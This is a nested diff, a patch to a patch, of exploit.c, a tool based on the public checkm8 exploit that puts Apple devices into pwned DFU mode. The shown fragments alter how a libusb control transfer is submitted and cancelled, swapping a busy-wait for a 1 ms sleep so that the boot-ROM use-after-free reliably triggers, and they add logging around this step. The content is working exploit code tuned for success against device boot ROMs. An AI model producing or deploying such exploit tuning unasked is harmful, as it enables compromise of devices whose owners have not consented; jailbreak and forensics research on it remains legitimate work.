@@ -1,5 +1,5 @@
 diff --git a/exploit.c b/exploit.c
-index bde417f..76b9fc9 100755
+index bde417f..10dff27 100755
 --- a/exploit.c
 +++ b/exploit.c
 @@ -3,11 +3,17 @@
@@ -20,7 +20,7 @@ index bde417f..76b9fc9 100755
  #ifdef DEBUG
  #define debug(x, args...) printf("[DEBUG] "x"\n", ##args)
  #else
-@@ -210,7 +216,215 @@ int get_exploit_configuration(uint16_t cpid, uint16_t* large_leak, uint16_t* hol
+@@ -210,7 +216,212 @@ int get_exploit_configuration(uint16_t cpid, uint16_t* large_leak, uint16_t* hol
      }
  }
  
@@ -120,14 +120,11 @@ index bde417f..76b9fc9 100755
 +    libusb_fill_control_setup(g_uaf_buf_8947, 0x21, 1, 0, 0, 0x800);
 +    libusb_fill_control_transfer(g_uaf_tr_8947, device->handle, g_uaf_buf_8947, NULL, NULL, 0);
 +    int sret = libusb_submit_transfer(g_uaf_tr_8947);
-+    // Match axi0mX ipwndfu: do NOT wait for URB completion; cancel immediately and do NOT run libusb_handle_events loop
-+    struct timespec a, b;
-+    clock_gettime(CLOCK_MONOTONIC, &a);
-+    double ns = 0;
-+    do {
-+        clock_gettime(CLOCK_MONOTONIC, &b);
-+        ns = (double)(b.tv_sec - a.tv_sec) * 1e9 + (double)(b.tv_nsec - a.tv_nsec);
-+    } while(ns < 150.0);
++    // On this host the setup URB needs time to go out on the wire before cancel;
++    // cancelling immediately after submit would drop the exploit setup packet before
++    // DFU ever sees it (URB not started on bus), so UaF never triggers and DNLOAD
++    // then times out. Give the setup URB ~1ms to finish on high-speed USB before cancel.
++    usleep(1000);
 +    int cret = libusb_cancel_transfer(g_uaf_tr_8947);
 +    char m[200];
 +    snprintf(m, sizeof(m), "UaF async transfer submitted (ret=%d) and cancelled immediately (cancel_ret=%d) without handle_events wait.", sret, cret);
@@ -236,7 +233,7 @@ index bde417f..76b9fc9 100755
      LOG("*** based on checkm8 exploit by axi0mX\n");
      LOG("**  pwned dfu for 32-bit devices based on belladonna by synackuk\n");
      LOG("**  improved by dora2_yururi\n");
-@@ -409,24 +623,65 @@ usb_device_t checkm8_exploit(usb_device_t device) {
+@@ -409,24 +620,65 @@ usb_device_t checkm8_exploit(usb_device_t device) {
      default_prog_cb(prog); // 98%
  
  #ifndef __APPLE__
@@ -307,7 +304,7 @@ index bde417f..76b9fc9 100755
      
      default_prog_cb(prog); // 100%
      debug("device is now in pwned DFU mode");
-@@ -1072,6 +1327,8 @@ void usage(char** argv) {
+@@ -1072,6 +1324,8 @@ void usage(char** argv) {
  }
  
  int main(int argc, char** argv) {
